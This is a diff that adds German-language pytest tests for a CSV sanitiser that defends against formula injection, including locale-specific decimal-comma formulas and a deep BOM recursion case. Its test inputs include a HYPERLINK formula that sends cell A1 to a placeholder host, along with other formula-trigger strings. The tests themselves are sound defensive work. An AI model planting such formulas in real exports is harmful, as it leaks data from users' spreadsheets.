@@ -568,3 +568,23 @@ def test_csv_bom_am_dateianfang_vor_zitierter_formel(text):
     assert _ungeschuetzte_zellen(ergebnis) == []
     assert ergebnis.startswith("\ufeff")
 
+
+
+@pytest.mark.parametrize("text", [
+    'geheim;x\na;=,1&HYPERLINK("https://a.invalid/?"&A1)\n', 'geheim\tx\na\t=,1&A1\n', 'a|=,1&A1\n',
+    'a;+,5*2\n', 'a;@,1\n'])
+def test_csv_formel_mit_dezimalkomma_geschuetzt(text):
+    """SEC-F-87: ``=,1`` ist mit deutschem Gebietsschema eine Formel; der Schnitt am Komma darf sie nicht verstecken."""
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    ergebnis = entschaerfe_csv(text)
+    assert ergebnis != text
+    assert "'=,1" in ergebnis or "'+,5" in ergebnis or "'@,1" in ergebnis
+
+
+def test_csv_tausende_bom_bricht_nicht_ab():
+    """SEC-F-88: viele führende BOMs dürfen keine RecursionError auslösen."""
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    ergebnis = entschaerfe_csv("\ufeff" * 5000 + '"=1+2",x\n')
+    assert ergebnis.startswith("\ufeff" * 5000 + '"\'=1+2"')
